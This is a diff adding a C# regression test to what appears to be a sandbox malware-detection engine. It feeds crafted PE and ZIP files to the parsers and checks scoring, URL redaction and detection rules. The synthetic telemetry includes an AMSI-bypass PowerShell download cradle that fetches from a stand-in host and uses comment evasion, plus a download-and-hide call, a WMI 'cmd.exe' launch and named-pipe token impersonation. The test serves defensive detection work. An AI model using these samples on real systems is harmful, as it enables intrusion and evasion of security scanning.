@@ -916,6 +916,244 @@ public sealed class DetectionV4IntegrationTests : IDisposable
     }
 
     // =========================================================================
+    // 5. Round 1 Hardening Regressions (OOM/ZIP DoS, Backfill, Redaction,
+    //    PS Comment Evasion, Adapter & Rule Bindings)
+    // =========================================================================
+
+    [Fact]
+    public void Round1SecurityAndPipelineHardeningRegressions()
+    {
+        DateTimeOffset t0 = new(2026, 12, 20, 15, 0, 0, TimeSpan.Zero);
+
+        // 5a. Crafted PE with high-bit RawPointer (0x80003000) + Import Table RVA ->
+        //     must NOT throw OverflowException/OutOfMemoryException in PeStaticInspector!
+        string craftedPePath = Path.Combine(_tempRoot, "highbit_rawptr_iat.exe");
+        byte[] craftedPe = new byte[0x1000];
+        craftedPe[0] = (byte)'M';
+        craftedPe[1] = (byte)'Z';
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(0x3C, 4), 0x80u);
+        int pe = 0x80;
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(pe, 4), 0x00004550u);
+        BinaryPrimitives.WriteUInt16LittleEndian(craftedPe.AsSpan(pe + 4, 2), 0x8664);
+        BinaryPrimitives.WriteUInt16LittleEndian(craftedPe.AsSpan(pe + 6, 2), 1);
+        BinaryPrimitives.WriteUInt16LittleEndian(craftedPe.AsSpan(pe + 20, 2), 0x00F0);
+        int opt = pe + 24;
+        BinaryPrimitives.WriteUInt16LittleEndian(craftedPe.AsSpan(opt, 2), 0x020B);
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(opt + 56, 4), 0x4000u);
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(opt + 60, 4), 0x0400u);
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(opt + 108, 4), 16u);
+        // Import Directory (DataDirectory[1] at opt + 112 + 8): RVA = 0x2000, Size = 0x40
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(opt + 120, 4), 0x2000u);
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(opt + 124, 4), 0x40u);
+        // Section 1: VirtualAddress = 0x2000, RawPointer = 0x80003000 (high-bit uint!)
+        int sec1 = opt + 0x00F0;
+        ".rdata\0\0"u8.CopyTo(craftedPe.AsSpan(sec1, 8));
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(sec1 + 8, 4), 0x1000u);
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(sec1 + 12, 4), 0x2000u);
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(sec1 + 16, 4), 0x1000u);
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(sec1 + 20, 4), 0x80003000u);
+        BinaryPrimitives.WriteUInt32LittleEndian(craftedPe.AsSpan(sec1 + 36, 4), 0x40000040u);
+        File.WriteAllBytes(craftedPePath, craftedPe);
+
+        PeStaticInspectionResult inspected = PeStaticInspector.InspectFile(craftedPePath);
+        Assert.True(inspected.IsPe);
+        using (FileStream craftedFs = File.OpenRead(craftedPePath))
+        {
+            PeStaticInspector.LightweightStaticHints hints = PeStaticInspector.ExtractLightweightStaticHints(craftedFs);
+            Assert.Equal(StaticCapabilityBits.None, hints.CapabilityBits);
+        }
+
+        // 5b. Crafted ZIP with EOCD claiming 60,000 entries -> NonPeStaticAnalyzer rejects central directory
+        //     in O(1) without allocating 60,000 ZipArchiveEntry objects!
+        string eocdBombPath = Path.Combine(_tempRoot, "eocd_60k.docx");
+        byte[] eocdBomb = new byte[64];
+        eocdBomb[0] = 0x50;
+        eocdBomb[1] = 0x4B;
+        eocdBomb[2] = 0x03;
+        eocdBomb[3] = 0x04;
+        int eocdPos = eocdBomb.Length - 22;
+        BinaryPrimitives.WriteUInt32LittleEndian(eocdBomb.AsSpan(eocdPos, 4), 0x06054B50u);
+        BinaryPrimitives.WriteUInt16LittleEndian(eocdBomb.AsSpan(eocdPos + 8, 2), 60_000);
+        BinaryPrimitives.WriteUInt16LittleEndian(eocdBomb.AsSpan(eocdPos + 10, 2), 60_000);
+        BinaryPrimitives.WriteUInt32LittleEndian(eocdBomb.AsSpan(eocdPos + 12, 4), 2_000_000u);
+        File.WriteAllBytes(eocdBombPath, eocdBomb);
+        StaticCapabilityProfile eocdProfile = StaticIntentAnalyzer.Shared.AnalyzeFile(
+            eocdBombPath,
+            @"C:\Users\SandvisorUser\Downloads\eocd_60k.docx",
+            StaticArtifactSourceKind.PreLaunchMapped);
+        Assert.Equal(StaticArtifactFormatKind.OfficeDocument, eocdProfile.FormatKind);
+
+        // 5c. JuliusScoringEngine.ApplyAsyncModelBackfill: same-cluster trailing Malicious drop invalidates
+        //     a stale benign model posterior from an earlier slice!
+        var weakSuspiciousHit = new JuliusFindingInput(
+            "SV.Exec.LolBin.PowerShellDownloadCradle", "SV.Exec.LolBin", "tree:same",
+            CoreAstaRuleLayer.Generic, TelemetrySignalSeverity.Medium, TelemetryTrustLevel.GuestReported,
+            1, IsStrong: false, BaseWeight: 18.0, PrimaryTactic: "Execution",
+            MaliciousAxes: [DetectionRadarAxes.Loader],
+            MaliciousContributions: [new(DetectionRadarAxes.Loader, 35, false, true)]);
+        JuliusDecisionResult slice0 = JuliusScoringEngine.EvaluateSlice(
+            new JuliusStateSnapshot(BootSeq: 1),
+            new JuliusSliceInput(0, t0, t0.AddSeconds(5), 5.0, true, false, false, null, [weakSuspiciousHit]));
+        var trailingMaliciousHit = new JuliusFindingInput(
+            "SV.Chain.Stealer.EtwBrowserCredExfil", "SV.Chain.Stealer.EtwOnly", "tree:same",
+            CoreAstaRuleLayer.Specific, TelemetrySignalSeverity.Critical, TelemetryTrustLevel.GuestReported,
+            1, IsStrong: true, IsIrreversibleCeiling30: true, BaseWeight: 44.0, PrimaryTactic: "Exfiltration",
+            MaliciousAxes: [DetectionRadarAxes.Stealer],
+            MaliciousContributions: [new(DetectionRadarAxes.Stealer, 90, true, true)],
+            IsRedline: true);
+        JuliusDecisionResult slice1 = JuliusScoringEngine.EvaluateSlice(
+            slice0.State,
+            new JuliusSliceInput(1, t0.AddSeconds(5), t0.AddSeconds(10), 5.0, true, false, false, null, [trailingMaliciousHit]));
+        Assert.True(slice1.DeterministicScore <= 30);
+
+        var staleBenignAnswer = new JuliusModelAnswer(0.99, 0.01, 0.0, 0.0, new Dictionary<string, double>(), new Dictionary<string, double>());
+        IReadOnlyList<JuliusBackfillSliceRecord> trailingRecords =
+        [
+            new JuliusBackfillSliceRecord(
+                SliceIndex: 0,
+                DeterministicScore: slice0.DeterministicScore,
+                HardCeiling: slice0.State.HardCeiling,
+                IsCriticalPartial: false,
+                HadAnyAstaSuspicious: true,
+                HadSpecificApiOrHostSuspicious: false,
+                OriginalSlice: slice0.Slice,
+                WorstClusterId: slice0.State.WorstClusterId,
+                NonQuietSliceCount: slice0.State.NonQuietSliceCount),
+            new JuliusBackfillSliceRecord(
+                SliceIndex: 1,
+                DeterministicScore: slice1.DeterministicScore,
+                HardCeiling: slice1.State.HardCeiling,
+                IsCriticalPartial: false,
+                HadAnyAstaSuspicious: true,
+                HadSpecificApiOrHostSuspicious: true,
+                OriginalSlice: slice1.Slice,
+                WorstClusterId: slice1.State.WorstClusterId,
+                HadStrongSpecificApiOrHost: true,
+                HadCriticalSpecificOrHost: true,
+                NonQuietSliceCount: slice1.State.NonQuietSliceCount),
+        ];
+        JuliusBackfillResult backfill = JuliusScoringEngine.ApplyAsyncModelBackfill(
+            slice1.State,
+            targetSliceIndex: 0,
+            modelAnswer: staleBenignAnswer,
+            trailingSlices: trailingRecords,
+            previousScoreBeforeTarget: 100);
+        Assert.True(
+            backfill.UpdatedSlices[^1].SafetyScore <= 30,
+            $"Stale benign backfill must not override same-cluster trailing Malicious score (got {backfill.UpdatedSlices[^1].SafetyScore}).");
+
+        // 5d. Zone 2 URL/endpoint redaction strips bits:/dns: prefixes and private/IMDS hosts.
+        Assert.Equal("bits:http://[PRIVATE_LAN_IP]/stage.exe", TelemetryContextRedactor.SanitizeUrlOrEndpointPrivateAndImdsHosts("bits:http://192.168.1.50/stage.exe"));
+        Assert.Equal("http://[CLOUD_IMDS]/latest/meta-data/", TelemetryContextRedactor.SanitizeUrlOrEndpointPrivateAndImdsHosts("http://169.254.169.254/latest/meta-data/"));
+        Assert.Equal("https://cdn.example.invalid/app.msi", TelemetryContextRedactor.SanitizeUrlOrEndpointPrivateAndImdsHosts("https://cdn.example.invalid/app.msi"));
+
+        // 5e. DetectionEventAdapter + Rules Round 1 fixes:
+        //     - PowerShell `# <#` line comment evasion does not swallow real payload!
+        //     - Office parentProcess -> PowerShell child spawn fires SV.Office.Macro.SpawnShellOrLolBin!
+        //     - Legacy non-TLV positional URLDownloadToFileW & SetFileAttributesW populate url & attrs!
+        //     - WMI ExecMethod with '.' separator (Win32_Process.Create) parses wmiClass & wmiMethod!
+        //     - NtCreateNamedPipeFile -> NtDuplicateToken fires SV.Hook.PrivEsc.NamedPipeImpersonate!
+        //     - AddVectoredExceptionHandler -> AmsiTampered signal fires SV.Hook.Inject.VehHardwareBreakpoint!
+        //     - Single host-unattributed packet does NOT trigger SV.Host.Network.UnattributedGuestEgress;
+        //       3 distinct external endpoints within 60s DO trigger it!
+        var adapter = new DetectionEventAdapter(bootSeq: 1);
+        var evaluator = new AstaRuleBatchEvaluator(BuiltInRulePackRegistry.AllRuleSets);
+        var adapted = new List<OpenEvent>();
+        var coincidences = new List<HookCoincidenceSignal>();
+
+        var batch = new GuestTelemetryBatch(
+            LastSequence: 100,
+            Processes:
+            [
+                new TelemetryProcessRecord(2000, 1000, "WINWORD.EXE", @"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE", "WINWORD.EXE doc.docx", t0, IsAlive: true, ProcessStartKey: 20000ul),
+                new TelemetryProcessRecord(2001, 2000, "powershell.exe", @"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "powershell.exe -nop", t0.AddSeconds(1), IsAlive: true, ProcessStartKey: 20010ul),
+                new TelemetryProcessRecord(2002, 1000, "loader.exe", @"C:\Users\SandvisorUser\Downloads\loader.exe", "loader.exe", t0.AddSeconds(1), IsAlive: true, ProcessStartKey: 20020ul),
+            ],
+            Files: [],
+            Registry: [],
+            Network: [],
+            ApiEvents:
+            [
+                new TelemetryApiEvent(50, t0.AddSeconds(2), 0x0505u, "Network", "URLDownloadToFileW", "urlmon.dll", "https://drop.invalid/a.exe, C:\\Temp\\a.exe", "0", "loader.exe", 2002, ProcessStartKey: 20020ul, CallerTrustTier: 1u),
+                new TelemetryApiEvent(51, t0.AddSeconds(2), 0x0205u, "File", "SetFileAttributesW", "kernel32.dll", @"C:\Temp\a.exe, attrs=0x6", "1", "loader.exe", 2002, ProcessStartKey: 20020ul, CallerTrustTier: 1u),
+                new TelemetryApiEvent(53, t0.AddSeconds(2), 0x0206u, "File", "NtCreateNamedPipeFile", "ntdll.dll", @"\Device\NamedPipe\potato", "0", "loader.exe", 2002, ProcessStartKey: 20020ul, CallerTrustTier: 1u),
+                new TelemetryApiEvent(54, t0.AddSeconds(3), 0x013Fu, "Process", "NtDuplicateToken", "ntdll.dll", "impersonation", "0", "loader.exe", 2002, ProcessStartKey: 20020ul, CallerTrustTier: 1u),
+                new TelemetryApiEvent(55, t0.AddSeconds(3), 0x0905u, "Evasion", "AddVectoredExceptionHandler", "ntdll.dll", "first=1", "1", "loader.exe", 2002, ProcessStartKey: 20020ul, CallerTrustTier: 1u),
+            ],
+            SecuritySignals:
+            [
+                new TelemetrySecuritySignal(56, t0.AddSeconds(4), "AmsiTampered", "Integrity", TelemetrySignalSeverity.Critical, TelemetryTrustLevel.GuestReported, 96, "HWBP on amsi!AmsiScanBuffer", null, "loader.exe", 2002, 20020ul, TelemetrySource.UserApiHook),
+            ],
+            StructuredEtwEvents:
+            [
+                new TelemetryStructuredEtwEvent(52, t0.AddSeconds(2), TelemetryStructuredEtwKind.WmiExec, 2002, 20020ul, "loader.exe", "ExecMethod", "Win32_Process.Create", "cmd.exe /c whoami"),
+            ],
+            ScriptBlobs:
+            [
+                new TelemetryScriptBlobEvent(57, t0.AddSeconds(4), TelemetryScriptBlobKind.PowerShellScriptBlock, 2001, 20010ul, "powershell.exe", "sb-comment-evasion", "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa", "PowerShell", "# <#\n[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')\nInvoke-Expression (New-Object Net.WebClient).DownloadString('https://drop.invalid/x.ps1')"),
+            ]);
+
+        adapter.AdaptGuestBatch(batch, adapted, coincidences);
+
+        OpenEvent psStart = Assert.Single(adapted, static e => e.Event == "process.start" && e.ProcessId == 2001);
+        Assert.Equal("winword.exe", psStart.Fields["parentProcess"], StringComparer.OrdinalIgnoreCase);
+
+        OpenEvent urlDl = Assert.Single(adapted, static e => e.Event == "api.call" && e.Fields.TryGetValue("api", out string? a) && a == "URLDownloadToFileW");
+        Assert.Contains("drop.invalid", urlDl.Fields["remoteUrl"], StringComparison.OrdinalIgnoreCase);
+
+        OpenEvent setAttr = Assert.Single(adapted, static e => e.Event == "api.call" && e.Fields.TryGetValue("api", out string? a) && a == "SetFileAttributesW");
+        Assert.Contains("HIDDEN", setAttr.Fields["fileAttributes"], StringComparison.OrdinalIgnoreCase);
+        Assert.Contains("SYSTEM", setAttr.Fields["fileAttributes"], StringComparison.OrdinalIgnoreCase);
+
+        OpenEvent wmiExec = Assert.Single(adapted, static e => e.Event == "wmi.exec");
+        Assert.Equal("ExecMethod:Create", wmiExec.Fields["action"]);
+        Assert.Equal("Win32_Process", wmiExec.Fields["wmiClass"]);
+
+        OpenEvent psScript = Assert.Single(adapted, static e => e.Event == "script.observe" && e.ProcessId == 2001);
+        Assert.Contains("AmsiUtils", psScript.Fields["content"], StringComparison.OrdinalIgnoreCase);
+        Assert.Contains("amsi_bypass", psScript.Fields["contentTags"], StringComparison.OrdinalIgnoreCase);
+        Assert.Contains("download_cradle", psScript.Fields["contentTags"], StringComparison.OrdinalIgnoreCase);
+
+        AstaBatchEvaluationResult batchMatches = evaluator.EvaluateBatch(adapted);
+        Assert.Contains(batchMatches.Matches, static m => m.RuleId == "SV.Office.Exec.SpawnShell");
+        Assert.Contains(batchMatches.Matches, static m => m.RuleId == "SV.Hook.PrivEsc.NamedPipeImpersonate");
+        Assert.Contains(batchMatches.Matches, static m => m.RuleId == "SV.Hook.Inject.VehHardwareBreakpoint");
+
+        // UnattributedGuestEgress threshold check: 1 external endpoint does NOT fire; 3 distinct endpoints DO!
+        long fakeMono = Stopwatch.GetTimestamp();
+        var hostAdapter = new DetectionEventAdapter(bootSeq: 1, timestampProvider: () => fakeMono);
+        var hostEvaluator = new AstaRuleBatchEvaluator(BuiltInRulePackRegistry.AllRuleSets);
+        var hostOut = new List<OpenEvent>();
+        hostAdapter.AdaptHostEvents(
+            [new TelemetryNetworkEvent(0, t0, "TCP", "198.51.100.1", null, 443, null, 0, false, 128)],
+            hostSecuritySignals: null,
+            outputEvents: hostOut,
+            deferUnattributedHostEvents: true);
+        fakeMono += Stopwatch.Frequency * 5;
+        hostAdapter.AdaptHostEvents(
+            [new TelemetryNetworkEvent(0, t0.AddSeconds(5), "TCP", "198.51.100.2", null, 443, null, 0, false, 128)],
+            hostSecuritySignals: null,
+            outputEvents: hostOut,
+            deferUnattributedHostEvents: true);
+        Assert.DoesNotContain(hostEvaluator.EvaluateBatch(hostOut).Matches, static m => m.RuleId == "SV.Host.Network.UnattributedGuestEgress");
+
+        hostOut.Clear();
+        fakeMono += Stopwatch.Frequency * 5;
+        hostAdapter.AdaptHostEvents(
+            [
+                new TelemetryNetworkEvent(0, t0.AddSeconds(10), "TCP", "198.51.100.3", null, 443, null, 0, false, 128),
+                new TelemetryNetworkEvent(0, t0.AddSeconds(11), "TCP", "198.51.100.4", null, 443, null, 0, false, 128),
+            ],
+            hostSecuritySignals: null,
+            outputEvents: hostOut,
+            deferUnattributedHostEvents: true);
+        fakeMono += Stopwatch.Frequency * 5;
+        hostAdapter.DrainExpiredPendingHostNetworkEvents(flushAll: false, hostOut);
+        AstaBatchEvaluationResult hostMatches = hostEvaluator.EvaluateBatch(hostOut);
+        Assert.Contains(hostMatches.Matches, static m => m.RuleId == "SV.Host.Network.UnattributedGuestEgress");
+    }
+
+    // =========================================================================
     // Synthetic Payload Builders
     // =========================================================================
 
